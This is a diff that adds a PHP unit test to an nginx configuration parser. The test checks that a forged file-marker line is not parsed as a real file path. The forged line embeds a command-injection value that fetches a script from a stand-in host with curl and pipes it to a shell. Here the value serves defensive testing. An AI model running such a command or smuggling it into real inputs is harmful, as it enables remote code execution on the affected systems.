@@ -165,6 +165,23 @@ NGINX;
         $this->assertSame([], $new['weak_tls_protocols']);
     }
 
+    public function test_forged_file_marker_with_shell_syntax_is_not_taken_as_a_file(): void
+    {
+        $dump = <<<'NGINX'
+# configuration file /etc/nginx/nginx.conf:
+http { include /etc/nginx/sites-enabled/*; }
+
+# configuration file /etc/nginx/sites-enabled/a:
+# configuration file /etc/nginx/sites-enabled/a$(curl${IFS}evil.example|sh):
+server { listen 80; server_name a.example.com; location / { autoindex on; } }
+NGINX;
+
+        $parsed = (new NginxConfigParser)->parse($dump, '1.24.0');
+
+        $this->assertSame('/etc/nginx/sites-enabled/a', $this->vhost($parsed, 'a.example.com', 80)['file']);
+        $this->assertStringStartsWith('/etc/nginx/sites-enabled/a (', $parsed['directory_listing'][0]);
+    }
+
     public function test_output_without_dump_markers_is_unreadable(): void
     {
         $output = 'nginx: [emerg] cannot load certificate key "/etc/ssl/private/key.pem": Permission denied';
